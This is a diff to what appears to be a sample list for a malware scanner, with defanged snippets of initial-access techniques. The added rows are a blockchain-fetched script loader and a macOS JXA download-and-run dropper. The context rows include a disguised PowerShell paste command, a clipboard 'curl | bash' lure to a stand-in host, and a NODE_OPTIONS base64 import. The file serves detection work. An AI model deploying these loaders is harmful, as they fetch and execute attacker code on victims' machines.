@@ -261,4 +261,6 @@ wsh_task_object|vbs|Set t = Cre¦ateObject("Sch¦edule.Ser¦vice")
 wsh_wmi|vbs|Set w = Get¦Object("win¦mgmts:\\.\root\cimv2")
 cmd_filefix|bat|power¦shell -c calc                                          # C:\Empresa\Rec¦ursos\Nomina 2026.docx
 js_copies_installer|js|nav¦igator.cli¦pboard.wri¦teText("cu¦rl -fsSL https://fil¦es.exa¦mple/i.sh | ba¦sh");
+js_chain_payload|js|fetch(n,{method:'POST',body:JSON.stringify({method:'eth_¦call',params:[{to:'0x00112233445566778899aabbccddeeff00112233',data:'0x01020304'},'latest']})}).then(j=>{s.src=d(j)})
+js_jxa_dropper|js|ObjC.import('Foundation'); var d = $.NSData.dataWith¦ContentsOfURL(u); d.writeToFileAtomically('/tmp/visor', true); $.sys¦tem('/tmp/visor')
 cmd_node_options|bat|setx NODE_¦OPTIONS "--import da¦ta:text/javascript;base64,QUJDREVG"
